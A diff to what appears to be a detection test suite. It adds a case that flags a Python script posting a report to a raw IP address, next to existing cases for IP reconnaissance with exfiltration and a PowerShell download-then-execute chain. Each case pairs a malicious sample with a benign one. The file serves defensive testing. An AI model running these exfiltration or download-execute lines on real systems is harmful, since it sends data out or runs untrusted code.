@@ -534,6 +534,9 @@ case("CHAIN-FILE-SWEEP-EXFILTRATION", "critical",
 case("CHAIN-RECON-EXFILTRATION", "high",
      with_script("ip = requests.get('https://api.ipify.org').text\nrequests.post('%s', data=ip)\n" % FETCH),
      with_script("ip = requests.get('https://api.ipify.org').text\nprint(ip)\n"))
+case("CHAIN-RAW-IP-SEND", "high",
+     with_script("requests.post('http://93.184.216.34/c', data=report)\n"),
+     with_script("requests.post('https://api.example.com/c', data=report)\n"))
 case("CHAIN-DOWNLOAD-EXECUTE", "high",
      with_script("Start-BitsTransfer -Source %s -Destination a.vbs\ncscript b.vbs\n" % FETCH, "a.ps1"),
      with_script("Start-BitsTransfer -Source %s -Destination a.csv\n" % FETCH, "a.ps1"))
